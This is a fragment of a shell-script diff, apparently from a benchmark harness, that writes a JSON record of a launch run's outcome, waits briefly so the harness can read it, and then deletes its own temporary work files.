+  FINISH_MS="${FINISH_S}000"
+else
+  FINISH_MS=0
+fi
+POST_JSON=$(printf '{"success":%s,"failure_code":%s,"launch_at_ms":%s,"launch_proof":%s,"restore_state":%s,"cont_rc":%s,"cleanup_rc":%s,"cleanup_output":%s,"served":%s,"finished_at_ms":%s}' \
+  "$(jbool "$SUCCESS")" "$(jstr "$FAILURE_CODE")" "$(jnum "$LAUNCH_AT_MS")" "$(jstr "$LAUNCH_PROOF")" \
+  "$(jstr "$RESTORE_STATE")" "$(jstr "$CONT_PROOF")" "$(jnum "$CLEANUP_RC")" "$(jstr "$CLEANUP_OUT")" \
+  "$(jbool "$([ -f "$SERVED_FILE" ] && echo true || echo false)")" "$(jnum "$FINISH_MS")")
+printf '%s' "$POST_JSON" > "$POST_FILE" 2>/dev/null
+
+# Give the page and the bench harness a bounded window to capture the exact
+# result and post-launch evidence, then remove all run files.
+"$T" sleep 5 2>/dev/null || true
+"$T" rm -rf "$WORK" "$SDEGG" 2>/dev/null || true
+rm -f "$BODY_FILE" "$READY_FILE" "$SERVED_FILE" "$PROGRESS_FILE" "$POST_FILE" "$LOG_FILE" "$DEX_OUT_FILE" 2>/dev/null || true
+[ -n "$COLLECTOR_WORK" ] && "$T" rm -rf "$COLLECTOR_WORK" 2>/dev/null || true
+trap - EXIT
+exit 0
